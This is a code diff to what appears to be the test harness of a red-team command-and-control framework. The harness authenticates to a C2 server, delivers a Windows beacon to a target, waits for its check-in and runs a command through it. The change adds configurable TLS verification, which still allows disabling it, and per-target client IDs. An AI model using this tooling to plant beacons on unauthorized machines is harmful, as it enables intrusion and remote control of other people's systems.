@@ -54,6 +54,40 @@ def _c2_base(payload: dict[str, Any]) -> str:
     return f"https://{host}:{port}"
 
 
+def _c2_tls_verify(payload: dict[str, Any]) -> bool | str:
+    """Resolve the C2 TLS trust anchor from the payload ``c2_tls_verify`` mode."""
+    mode = payload.get("c2_tls_verify", "auto")
+    if mode is False:
+        return False
+    if mode is True:
+        return True
+    text = str(mode or "").strip()
+    if text.lower() == "false":
+        return False
+    if text.lower() == "true":
+        return True
+    if text and text.lower() != "auto":
+        candidate = Path(text).expanduser()
+        if candidate.is_file():
+            return str(candidate)
+    cert = REPO_ROOT / "cert.pem"
+    return str(cert) if cert.is_file() else False
+
+
+def _c2_ssl_context(payload: dict[str, Any]) -> ssl.SSLContext:
+    """Return a C2 TLS context that honours ``c2_tls_verify``."""
+    verify = _c2_tls_verify(payload)
+    context = ssl.create_default_context()
+    if verify is False:
+        context.check_hostname = False
+        context.verify_mode = ssl.CERT_NONE
+    elif verify is True:
+        return context
+    else:
+        context.load_verify_locations(cafile=str(verify))
+    return context
+
+
 def _check_c2_auth(payload: dict[str, Any]) -> tuple[bool, str, str]:
     """Verify the live source credentials authenticate against the C2 API."""
     from modules.c2_credentials import read_credentials
@@ -64,7 +98,7 @@ def _check_c2_auth(payload: dict[str, Any]) -> tuple[bool, str, str]:
     token = base64.b64encode(f"{user}:{password}".encode()).decode()
     request = urllib.request.Request(f"{_c2_base(payload)}/api/dashboard")
     request.add_header("Authorization", f"Basic {token}")
-    context = ssl._create_unverified_context()
+    context = _c2_ssl_context(payload)
     try:
         with urllib.request.urlopen(request, context=context, timeout=10) as response:
             return response.status == 200, f"HTTP {response.status} for {user}", response.read(300).decode("utf-8", "replace")
@@ -123,15 +157,20 @@ def _beacon_config_matches() -> tuple[bool, str, str]:
     return ok, "staged beacon config matches live credentials" if ok else "staged beacon config is stale", output
 
 
-def _deploy(target: str, payload: dict[str, Any], wait_s: float) -> tuple[bool, str, str]:
+def _deploy(target: str, payload: dict[str, Any], wait_s: float, client_id: str = "") -> tuple[bool, str, str]:
     """Run the direct Windows beacon delivery and wait for a real check-in."""
-    from modules.lazy_handoff import _deploy_windows_beacon_only, _wait_for_beacon_client
+    from modules.lazy_handoff import (
+        _deploy_windows_beacon_only,
+        _handoff_client_id,
+        _wait_for_beacon_client,
+    )
 
-    lines: list[str] = []
-    launched = _deploy_windows_beacon_only(payload, lines.append, SESSIONS_DIR, target)
+    client_id = client_id or _handoff_client_id(target)
+    lines: list[str] = [f"[e2e] deployment client_id={client_id}"]
+    launched = _deploy_windows_beacon_only(payload, lines.append, SESSIONS_DIR, target, client_id)
     if not launched:
         return False, "direct beacon delivery did not launch", "\n".join(lines)
-    client = _wait_for_beacon_client(target, SESSIONS_DIR, payload, wait_s, lines.append)
+    client = _wait_for_beacon_client(target, SESSIONS_DIR, payload, wait_s, lines.append, client_id)
     ok = bool(client)
     detail = f"client={client or '<none>'} check-in {'confirmed' if ok else 'missing'}"
     return ok, detail, "\n".join(lines)
@@ -172,13 +211,16 @@ def run_e2e(
     ok, detail, output = _winrm_tasklist(target, payload)
     steps.append(_step("remote_process_before", ok, detail, output))
 
+    from modules.lazy_handoff import _handoff_client_id
+
+    deployment_id = _handoff_client_id(target)
     if replace:
-        ok, detail, output = _deploy(target, payload, wait_s)
+        ok, detail, output = _deploy(target, payload, wait_s, deployment_id)
         steps.append(_step("deploy_and_checkin", ok, detail, output))
     else:
         steps.append(_step("deploy_and_checkin", True, "replace=False; skipped", ""))
 
-    client_id = "lazyown_auto"
+    client_id = deployment_id
     ok, detail, output = _round_trip(client_id, payload) if steps[-1]["ok"] else (False, "skipped: no check-in", "")
     steps.append(_step("command_round_trip", ok, detail, output))
 
